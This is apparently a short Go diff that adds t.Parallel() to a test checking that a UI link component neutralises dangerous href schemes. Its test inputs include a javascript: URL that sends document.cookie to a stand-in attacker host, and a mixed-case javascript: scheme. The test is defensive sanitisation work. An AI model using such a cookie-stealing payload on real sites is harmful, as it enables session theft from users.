@@ -12,6 +12,7 @@ import (
 // is anchored to real rendered output rather than to a string match on emitted
 // Go. It is the only end-to-end half of the property available in this package.
 func TestUILinkNeutralizesBadScheme(t *testing.T) {
+	t.Parallel()
 	for _, href := range []string{
 		"javascript:fetch('//attacker.test/'+document.cookie)",
 		"JavaScript:PWN()",
